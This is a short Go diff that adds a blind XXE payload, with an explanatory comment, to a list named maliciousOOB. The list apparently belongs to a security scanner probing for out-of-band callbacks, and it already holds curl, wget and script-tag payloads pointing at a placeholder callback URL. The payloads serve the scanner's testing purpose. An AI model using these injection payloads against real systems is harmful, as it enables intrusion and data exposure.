@@ -86,6 +86,9 @@ var maliciousOOB = []string{
 	"curl {{OOB_URL}}",
 	"wget {{OOB_URL}}",
 	"<script src=\"{{OOB_URL}}\"></script>",
+	// Blind XXE: a parser that resolves external entities fetches the URL, with nothing of it in
+	// the response, so only the callback shows it.
+	`<?xml version="1.0"?><!DOCTYPE r [<!ENTITY % x SYSTEM "{{OOB_URL}}"> %x;]><r/>`,
 }
 
 // ─── Type confusion values ──────────────────────────────
